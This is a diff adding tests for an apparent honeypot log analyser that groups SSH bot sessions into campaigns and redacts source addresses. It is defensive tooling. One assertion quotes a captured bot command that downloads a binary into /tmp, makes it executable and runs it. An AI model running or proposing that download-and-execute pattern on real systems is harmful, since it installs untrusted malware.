@@ -243,3 +243,69 @@ def test_show_lists_installed_key_fingerprints(tmp_path):
     _, out, _ = run("show", "a1b2", str(tmp_path))
     assert "installed keys:" in out
     assert f"{key_fingerprint('ssh-ed25519', material)} ssh-ed25519 mdrfckr" in out
+
+
+# --- honeylab campaigns ------------------------------------------------------------------
+
+
+def two_bots_same_script(tmp_path: Path) -> Path:
+    """The fixture's bot session, and a second bot running the same script from another
+    address with another download server."""
+    second = []
+    for raw in LINES[:12]:
+        event = json.loads(raw)
+        event["session"] = "b2b2b2b2b2b2"
+        event["src_ip"] = "198.51.100.77"
+        event["timestamp"] = event["timestamp"].replace("T10:", "T11:")
+        for field in ("input", "url"):
+            if field in event:
+                event[field] = event[field].replace("198.51.100.20", "203.0.113.50")
+        second.append(json.dumps(event).encode() + b"\n")
+    (tmp_path / "cowrie.json").write_bytes(b"".join(LINES[:12]) + b"".join(second))
+    return tmp_path
+
+
+def test_campaigns_lists_the_shared_script(tmp_path):
+    code, out, _ = run("campaigns", str(two_bots_same_script(tmp_path)))
+    assert code == 0
+    row = out.splitlines()[1].split()
+    assert row[1:3] == ["2", "2"]  # two sessions, two sources
+    assert "file+shape" in out  # same file hash and same command shape
+    assert "T1105" in out
+    for ip in ("203.0.113.7", "198.51.100.77", "198.51.100.20", "203.0.113.50"):
+        assert ip not in out
+
+
+def test_no_campaigns(logs):
+    _, out, _ = run("campaigns", str(logs))
+    assert "no campaigns" in out
+
+
+def test_campaign_detail(tmp_path):
+    folder = two_bots_same_script(tmp_path)
+    _, listing, _ = run("campaigns", str(folder))
+    campaign_id = listing.splitlines()[1].split()[0]
+    code, out, _ = run("campaigns", str(folder), "--id", campaign_id.lower())
+    assert code == 0
+    assert f"campaign {campaign_id}: 2 sessions from 2 sources" in out
+    assert "id from: file 5e884898da280471" in out  # a file outranks a shape
+    assert "cd /tmp; wget <url>; chmod +x x86; ./x86" in out
+    assert "SSH-2.0-Go  hassh 0a07365cc01fa9fc82608ba4019af499" in out
+    assert "a1b2c3d4e5f6" in out and "b2b2b2b2b2b2" in out
+    for ip in ("203.0.113.7", "198.51.100.77"):
+        assert ip not in out
+
+
+def test_unknown_campaign(tmp_path):
+    code, _, err = run("campaigns", str(two_bots_same_script(tmp_path)), "--id", "X-00000000")
+    assert code == 1 and "no campaign X-00000000" in err
+
+
+def test_show_names_the_campaign(tmp_path):
+    _, out, _ = run("show", "a1b2", str(two_bots_same_script(tmp_path)))
+    assert "  campaign F-" in out and "(with 1 other sessions)" in out
+
+
+def test_show_without_campaign(logs):
+    _, out, _ = run("show", "a1b2", str(logs))
+    assert "campaign" not in out
